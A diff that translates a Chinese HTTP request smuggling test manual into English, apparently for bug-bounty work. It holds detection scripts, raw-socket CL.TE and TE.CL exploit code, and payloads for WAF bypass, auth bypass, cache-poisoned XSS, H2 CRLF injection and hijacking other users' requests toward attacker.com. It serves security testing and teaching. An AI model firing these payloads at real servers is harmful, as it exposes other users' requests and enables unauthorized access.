@@ -1,34 +1,34 @@
-> 结构：上半原有是主线（CL.TE / TE.CL）；下半补充 + 文末附件加深 H2。先时间差确认再走私。
+> Structure: the upper half is the original main line (CL.TE / TE.CL); the lower half is the supplement + the appendix at the end deepens H2. Confirm the timing delta first, then smuggle.
 >
-> 与 `src-value-hunting` 冲突时以 rules 为准。只能探到解析差、没有绕 WAF/劫持/投毒 → 默认不写。
+> When it conflicts with `src-value-hunting`, rules win. If you only found a parsing difference and did not bypass a WAF/hijack/poison anything → do not write it up by default.
 
-## 一、原有知识库
+## I. Original Knowledge Base
 
-# HTTP 请求走私测试手册
+# HTTP Request Smuggling Test Manual
 
-## 一、HTTP 请求走私原理
+## I. HTTP Request Smuggling Principles
 
-### 核心问题
+### Core Problem
 
-前端服务器（CDN/负载均衡器）与后端服务器对 HTTP 请求边界的解析不一致。
+The front-end server (CDN/load balancer) and the back-end server disagree on where the HTTP request boundaries are.
 
 ```
-客户端 → 前端服务器 → 后端服务器
+Client → front-end server → back-end server
 
-前端: 用 Content-Length 判断请求结束
-后端: 用 Transfer-Encoding 判断请求结束
+Front end: uses Content-Length to decide where the request ends
+Back end: uses Transfer-Encoding to decide where the request ends
 
-结果: 前端认为是1个请求，后端认为是2个请求
-     → 第2个请求被"走私"到后端
+Result: the front end thinks it is 1 request, the back end thinks it is 2 requests
+     → the 2nd request is "smuggled" to the back end
 ```
 
 ---
 
-## 二、三种类型
+## II. The Three Types
 
 ### 2.1 CL.TE（Content-Length vs Transfer-Encoding）
 
-**前端用 Content-Length，后端用 Transfer-Encoding**
+**Front end uses Content-Length, back end uses Transfer-Encoding**
 
 ```http
 POST / HTTP/1.1
@@ -41,13 +41,13 @@ Transfer-Encoding: chunked
 G
 ```
 
-**解析差异**:
-- 前端: 读取 6 字节（`0\r\n\r\nG`），认为请求结束
-- 后端: 看到 `Transfer-Encoding: chunked`，读取 `0\r\n\r\n`（结束标记），剩余 `G` 被当作下一个请求的开头
+**Parsing difference**:
+- Front end: reads 6 bytes (`0\r\n\r\nG`) and considers the request finished
+- Back end: sees `Transfer-Encoding: chunked`, reads `0\r\n\r\n` (end marker), the remaining `G` is treated as the start of the next request
 
-### 2.2 TE.CL（Transfer-Encoding vs Content-Length）
+### 2.2 TE.CL (Transfer-Encoding vs Content-Length)
 
-**前端用 Transfer-Encoding，后端用 Content-Length**
+**Front end uses Transfer-Encoding, back end uses Content-Length**
 
 ```http
 POST / HTTP/1.1
@@ -66,13 +66,13 @@ x=1
 
 ```
 
-**解析差异**:
-- 前端: 读取 chunked 编码直到 `0\r\n\r\n`，认为请求结束
-- 后端: 只读取 4 字节（`5c\r\n`），剩余内容被当作下一个请求
+**Parsing difference**:
+- Front end: reads the chunked encoding until `0\r\n\r\n` and considers the request finished
+- Back end: reads only 4 bytes (`5c\r\n`), the remaining content is treated as the next request
 
-### 2.3 TE.TE（Transfer-Encoding 混淆）
+### 2.3 TE.TE (Transfer-Encoding obfuscation)
 
-**两端都用 Transfer-Encoding，但可通过混淆绕过其中一端**
+**Both ends use Transfer-Encoding, but obfuscation can bypass one of them**
 
 ```http
 POST / HTTP/1.1
@@ -89,7 +89,7 @@ GPOST / HTTP/1.1
 
 ```
 
-**混淆方式**:
+**Obfuscation variants**:
 ```
 Transfer-Encoding: chunked
 Transfer-Encoding: x
@@ -97,26 +97,26 @@ Transfer-Encoding: chunked, x
 Transfer-Encoding: chunked
 Transfer-Encoding: identity
 Transfer-Encoding: chunked
-Transfer-encoding: chunked  (小写 e)
-Transfer-Encoding : chunked  (冒号前有空格)
-Transfer-Encoding: chunked   (末尾有空格)
+Transfer-encoding: chunked  (lowercase e)
+Transfer-Encoding : chunked  (space before the colon)
+Transfer-Encoding: chunked   (trailing space)
 Transfer-Encoding:[tab]chunked
 ```
 
 ---
 
-## 三、检测方法
+## III. Detection Methods
 
-### 3.1 时间差检测
+### 3.1 Time-delta Detection
 
 ```python
 import socket
 import time
 
 def detect_cl_te(host, port=443):
-    """检测 CL.TE 走私"""
+    """Detect CL.TE smuggling"""
     
-    # 构造走私请求
+    # Build the smuggled request
     smuggled = (
         "POST / HTTP/1.1\r\n"
         f"Host: {host}\r\n"
@@ -128,7 +128,7 @@ def detect_cl_te(host, port=443):
         "X"
     )
     
-    # 发送请求
+    # Send the request
     sock = socket.create_connection((host, port))
     if port == 443:
         import ssl
@@ -136,7 +136,7 @@ def detect_cl_te(host, port=443):
     
     sock.sendall(smuggled.encode())
     
-    # 立即发送第二个请求
+    # Immediately send the second request
     normal = (
         "GET / HTTP/1.1\r\n"
         f"Host: {host}\r\n"
@@ -144,23 +144,23 @@ def detect_cl_te(host, port=443):
     )
     sock.sendall(normal.encode())
     
-    # 测量响应时间
+    # Measure the response time
     start = time.time()
     response = sock.recv(4096)
     elapsed = time.time() - start
     
     sock.close()
     
-    # 如果响应延迟 > 10s，可能存在走私
-    # 原因: 后端等待走私请求的剩余部分（"X" 后面的内容）
+    # If the response is delayed > 10s, smuggling may exist
+    # Reason: the back end is waiting for the rest of the smuggled request (the content after "X")
     if elapsed > 10:
-        print(f"可能存在 CL.TE 走私（延迟 {elapsed:.2f}s）")
+        print(f"Possible CL.TE smuggling (delay {elapsed:.2f}s)")
         return True
     
     return False
 ```
 
-### 3.2 CL.TE 检测 Payload
+### 3.2 CL.TE Detection Payload
 
 ```http
 POST / HTTP/1.1
@@ -173,11 +173,11 @@ Z
 Q
 ```
 
-**预期行为**:
-- 如果返回超时或 400 错误 → 可能存在 CL.TE
-- 原因: 后端读取 chunked 编码，等待 `Q` 后面的数据
+**Expected behavior**:
+- If it returns a timeout or a 400 error → CL.TE may exist
+- Reason: the back end reads the chunked encoding and waits for the data after `Q`
 
-### 3.3 TE.CL 检测 Payload
+### 3.3 TE.CL Detection Payload
 
 ```http
 POST / HTTP/1.1
@@ -190,31 +190,31 @@ Transfer-Encoding: chunked
 X
 ```
 
-**预期行为**:
-- 如果返回超时 → 可能存在 TE.CL
-- 原因: 后端读取 6 字节（`0\r\n\r\nX`），但前端已认为请求结束
+**Expected behavior**:
+- If it returns a timeout → TE.CL may exist
+- Reason: the back end reads 6 bytes (`0\r\n\r\nX`), but the front end already considers the request finished
 
-### 3.4 smuggler.py 工具
+### 3.4 smuggler.py Tool
 
 ```bash
-# 安装
+# Install
 git clone https://github.com/defparam/smuggler.git
 cd smuggler
 python3 smuggler.py -h
 
-# 自动检测
+# Auto-detect
 python3 smuggler.py -u https://target.com/
 
-# 指定检测类型
+# Specify the detection type
 python3 smuggler.py -u https://target.com/ -t CL.TE
 python3 smuggler.py -u https://target.com/ -t TE.CL
 ```
 
 ---
 
-## 四、利用场景
+## IV. Exploitation Scenarios
 
-### 4.1 绕过前端安全控制（WAF/ACL）
+### 4.1 Bypassing Front-End Security Controls (WAF/ACL)
 
 ```http
 POST /admin HTTP/1.1
@@ -232,9 +232,9 @@ Content-Length: 15
 userId=123
 ```
 
-**效果**: 前端 WAF 只看到 `POST /admin`（可能允许），但后端实际执行 `POST /admin/deleteUser`（敏感操作）
+**Effect**: the front-end WAF only sees `POST /admin` (possibly allowed), but the back end actually executes `POST /admin/deleteUser` (sensitive operation)
 
-### 4.2 请求劫持（捕获其他用户的请求）
+### 4.2 Request Hijacking (Capturing Other Users' Requests)
 
 ```http
 POST / HTTP/1.1
@@ -251,9 +251,9 @@ Content-Length: 500
 x=
 ```
 
-**效果**: 下一个用户的请求会被拼接到 `x=` 后面，发送到 `attacker.com`
+**Effect**: the next user's request gets concatenated after `x=` and sent to `attacker.com`
 
-### 4.3 缓存投毒
+### 4.3 Cache Poisoning
 
 ```http
 POST / HTTP/1.1
@@ -273,9 +273,9 @@ Content-Type: application/javascript
 alert('XSS')
 ```
 
-**效果**: 将恶意响应缓存到正常 URL（`/static/js/app.js`），所有用户访问时触发 XSS
+**Effect**: the malicious response gets cached under a normal URL (`/static/js/app.js`), triggering XSS for every user who visits it
 
-### 4.4 反射型 XSS 升级为存储型
+### 4.4 Escalating Reflected XSS to Stored XSS
 
 ```http
 POST / HTTP/1.1
@@ -290,9 +290,9 @@ Host: target.com
 
 ```
 
-**效果**: 走私的请求触发反射型 XSS，响应被缓存，变成存储型 XSS
+**Effect**: the smuggled request triggers reflected XSS, the response gets cached and becomes stored XSS
 
-### 4.5 绕过认证
+### 4.5 Bypassing Authentication
 
 ```http
 POST / HTTP/1.1
@@ -308,13 +308,13 @@ Authorization: Bearer INTERNAL_TOKEN
 
 ```
 
-**效果**: 走私请求从内部发起，绕过外部认证检查
+**Effect**: the smuggled request originates from the inside and bypasses the external authentication check
 
 ---
 
-## 五、HTTP/2 降级走私
+## V. HTTP/2 Downgrade Smuggling
 
-### 5.1 H2.CL（HTTP/2 → HTTP/1.1 + Content-Length）
+### 5.1 H2.CL (HTTP/2 → HTTP/1.1 + Content-Length)
 
 ```python
 import h2.connection
@@ -322,7 +322,7 @@ import socket
 import ssl
 
 def h2_smuggling():
-    # 建立 HTTP/2 连接
+    # Establish the HTTP/2 connection
     sock = socket.create_connection(('target.com', 443))
     sock = ssl.wrap_socket(sock)
     
@@ -330,35 +330,35 @@ def h2_smuggling():
     conn.initiate_connection()
     sock.sendall(conn.data_to_send())
     
-    # 发送带有 Content-Length 的请求
-    # HTTP/2 不应该有 Content-Length，但降级到 HTTP/1.1 时会保留
+    # Send a request with Content-Length
+    # HTTP/2 should not have Content-Length, but it is kept when downgrading to HTTP/1.1
     headers = [
         (':method', 'POST'),
         (':path', '/'),
         (':authority', 'target.com'),
         (':scheme', 'https'),
-        ('content-length', '100'),  # 恶意 Content-Length
+        ('content-length', '100'),  # malicious Content-Length
     ]
     
     conn.send_headers(1, headers)
-    conn.send_data(1, b'x' * 50)  # 只发送 50 字节
+    conn.send_data(1, b'x' * 50)  # send only 50 bytes
     
     sock.sendall(conn.data_to_send())
 ```
 
-### 5.2 CRLF 注入在 HTTP/2 头部
+### 5.2 CRLF Injection in HTTP/2 Headers
 
 ```python
-# HTTP/2 头部中注入 CRLF
+# Inject CRLF in an HTTP/2 header
 headers = [
     (':method', 'GET'),
     (':path', '/'),
     (':authority', 'target.com'),
     (':scheme', 'https'),
-    ('foo', 'bar\r\nTransfer-Encoding: chunked'),  # 注入
+    ('foo', 'bar\r\nTransfer-Encoding: chunked'),  # injection
 ]
 
-# 降级到 HTTP/1.1 时变成:
+# When downgraded to HTTP/1.1 it becomes:
 # GET / HTTP/1.1
 # Host: target.com
 # foo: bar
@@ -367,27 +367,27 @@ headers = [
 
 ---
 
-## 六、实战 PoC
+## VI. Field PoC
 
-### 6.1 原始 Socket 发送
+### 6.1 Raw Socket Sending
 
 ```python
 import socket
 import ssl
 
 def send_smuggled_request(host, port, payload):
-    """发送走私请求"""
+    """Send the smuggled request"""
     
-    # 建立连接
+    # Establish the connection
     sock = socket.create_connection((host, port))
     if port == 443:
         context = ssl.create_default_context()
         sock = context.wrap_socket(sock, server_hostname=host)
     
-    # 发送 payload
+    # Send the payload
     sock.sendall(payload.encode())
     
-    # 接收响应
+    # Receive the response
     response = b''
     while True:
         try:
@@ -401,7 +401,7 @@ def send_smuggled_request(host, port, payload):
     sock.close()
     return response.decode('utf-8', errors='ignore')
 
-# CL.TE 走私示例
+# CL.TE smuggling example
 payload = (
     "POST / HTTP/1.1\r\n"
     "Host: target.com\r\n"
@@ -417,13 +417,13 @@ response = send_smuggled_request('target.com', 443, payload)
 print(response)
 ```
 
-### 6.2 完整 CL.TE 利用
+### 6.2 Full CL.TE Exploitation
 
 ```python
 def exploit_cl_te(host, port=443):
-    """CL.TE 走私攻击"""
+    """CL.TE smuggling attack"""
     
-    # 构造走私请求（访问管理员接口）
+    # Build the smuggled request (accessing the admin interface)
     smuggled = (
         "POST / HTTP/1.1\r\n"
         f"Host: {host}\r\n"
@@ -444,10 +444,10 @@ def exploit_cl_te(host, port=443):
     if port == 443:
         sock = ssl.wrap_socket(sock, server_hostname=host)
     
-    # 发送走私请求
+    # Send the smuggled request
     sock.sendall(smuggled.encode())
     
-    # 发送正常请求（会被拼接到走私请求后）
+    # Send the normal request (it gets concatenated after the smuggled request)
     normal = (
         "GET / HTTP/1.1\r\n"
         f"Host: {host}\r\n"
@@ -455,20 +455,20 @@ def exploit_cl_te(host, port=443):
     )
     sock.sendall(normal.encode())
     
-    # 接收响应
+    # Receive the response
     response = sock.recv(8192).decode('utf-8', errors='ignore')
     sock.close()
     
     return response
 ```
 
-### 6.3 完整 TE.CL 利用
+### 6.3 Full TE.CL Exploitation
 
 ```python
 def exploit_te_cl(host, port=443):
-    """TE.CL 走私攻击"""
+    """TE.CL smuggling attack"""
     
-    # 计算 chunked 编码长度
+    # Compute the chunked encoding length
     smuggled_request = (
         "GPOST /admin HTTP/1.1\r\n"
         f"Host: {host}\r\n"
@@ -478,7 +478,7 @@ def exploit_te_cl(host, port=443):
         "x=1"
     )
     
-    chunk_size = hex(len(smuggled_request))[2:]  # 转16进制
+    chunk_size = hex(len(smuggled_request))[2:]  # to hex
     
     payload = (
         "POST / HTTP/1.1\r\n"
@@ -505,58 +505,58 @@ def exploit_te_cl(host, port=443):
 
 ---
 
-## 七、Burp Suite 测试
+## VII. Burp Suite Testing
 
-### HTTP Request Smuggler 插件
-
-```
-1. 安装: Burp → Extender → BApp Store → HTTP Request Smuggler
-2. 使用: 右键请求 → Extensions → Smuggle probe
-3. 查看结果: 插件自动测试 CL.TE, TE.CL, TE.TE
-```
-
-### 手动测试步骤
+### HTTP Request Smuggler Extension
 
 ```
-1. 抓取正常请求
-2. 修改为走私 payload
-3. 发送到 Repeater
-4. 观察响应时间和内容
-5. 如果超时或异常 → 可能存在走私
+1. Install: Burp → Extender → BApp Store → HTTP Request Smuggler
+2. Use: right-click the request → Extensions → Smuggle probe
+3. View results: the extension automatically tests CL.TE, TE.CL, TE.TE
+```
+
+### Manual Test Steps
+
+```
+1. Capture a normal request
+2. Modify it into a smuggling payload
+3. Send it to Repeater
+4. Observe the response time and content
+5. If it times out or behaves abnormally → smuggling may exist
 ```
 
 ---
 
-## 八、防护检测
+## VIII. Protection Detection
 
 ```python
-# 检测是否有走私防护
+# Detect whether smuggling protections are in place
 
-# 1. 请求规范化
-# 特征: 同时存在 CL 和 TE 时，服务器拒绝请求（400 Bad Request）
+# 1. Request normalization
+# Signature: the server rejects the request when both CL and TE are present (400 Bad Request)
 
-# 2. 前后端一致性
-# 特征: 前后端使用相同的解析逻辑
+# 2. Front-end/back-end consistency
+# Signature: front end and back end use the same parsing logic
 
-# 3. HTTP/2 强制
-# 特征: 不支持 HTTP/1.1，强制使用 HTTP/2
+# 3. HTTP/2 enforcement
+# Signature: HTTP/1.1 is not supported, HTTP/2 is enforced
 
-# 4. 严格的头部验证
-# 特征: 拒绝畸形的 Transfer-Encoding 头
+# 4. Strict header validation
+# Signature: malformed Transfer-Encoding headers are rejected
 ```
 
 ---
 
-## 十、注意事项
+## X. Notes
 
-1. **测试环境**: 优先在测试环境测试，生产环境谨慎
-2. **影响范围**: 走私可能影响其他用户，测试时注意
-3. **PoC 证据**: 保存完整的请求和响应
-4. **及时报告**: 发现走私漏洞后立即报告，不要深入利用
+1. **Test environment**: test in a test environment first, be careful in production
+2. **Impact scope**: smuggling can affect other users, keep that in mind while testing
+3. **PoC evidence**: save the complete request and response
+4. **Report promptly**: report a smuggling vulnerability as soon as you find it, do not go deeper into exploitation
 
 ---
 
-## 二、补充：request-smuggling
+## II. Supplement: request-smuggling
 
 ### request-smuggling
 
@@ -844,7 +844,7 @@ fetch("https://target.example/vulnerable", {
 ---
 
 
-## 附件：H2_SMUGGLING_VARIANTS
+## Appendix: H2_SMUGGLING_VARIANTS
 
 ### HTTP/2 Smuggling Variants & Advanced Desync Techniques
 
